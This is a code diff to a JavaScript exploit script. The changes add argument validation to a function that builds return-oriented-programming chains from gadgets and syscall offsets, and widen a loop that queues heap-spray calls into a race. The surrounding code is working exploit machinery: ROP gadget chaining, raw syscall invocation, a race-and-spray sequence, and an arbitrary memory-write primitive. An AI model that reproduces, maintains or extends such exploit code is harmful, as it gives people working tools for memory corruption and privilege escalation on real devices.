@@ -817,6 +817,7 @@ function run(){
                   plog("X1408S-PARKSREADY","n="+parkWorkers.length);
                   var s2Lo=Number(rig2.S&0xffffffffn), s2Hi=Number((rig2.S>>32n)&0xffffffffn);
                   var wBuildCalls=function(rig,calls,startAddr,doneAddr,finalSave,delayCalls){
+                    if(!Array.isArray(calls)) throw new TypeError("wBuildCalls: calls must be an array");
                     var insts=[];
                     if(startAddr){ insts.push(G.POP_RAX); insts.push(1n); insts.push(G.POP_RDI); insts.push(startAddr); insts.push(G.MRDIAX); }
                     var dc=delayCalls|0;
@@ -826,8 +827,13 @@ function run(){
                     var targetParity=-1;
                     for(var ci=0;ci<calls.length;ci++){
                       var call=calls[ci];
+                      if(!call || typeof call!=="object") throw new TypeError("wBuildCalls: invalid call at index "+ci);
+                      var args=call.args===undefined?[]:call.args;
+                      if(!Array.isArray(args)) throw new TypeError("wBuildCalls: args must be an array at index "+ci);
+                      if(args.length>ag.length) throw new RangeError("wBuildCalls: too many arguments at index "+ci);
+                      if(call.raw===undefined && SYSOFF[call.num]===undefined) throw new TypeError("wBuildCalls: unknown syscall at index "+ci);
                       if(targetParity>=0 && ((insts.length&1)!==targetParity)) insts.push(G.XOR);
-                      for(var ai=0;ai<call.args.length;ai++){ insts.push(ag[ai]); insts.push(call.args[ai]); }
+                      for(var ai=0;ai<args.length;ai++){ insts.push(ag[ai]); insts.push(args[ai]); }
                       if(targetParity<0) targetParity=insts.length&1;
                       if(call.rax!==undefined){ insts.push(G.XOR); insts.push(G.POP_RAX); insts.push(BigInt(call.rax)); }
                       insts.push(call.raw!==undefined ? BigInt(call.raw) : (mp+BigInt(SYSOFF[call.num])));
@@ -1108,7 +1114,7 @@ function run(){
                     for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<sprayCalls.length; sw++) raceCalls.push(sprayCalls[sw]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
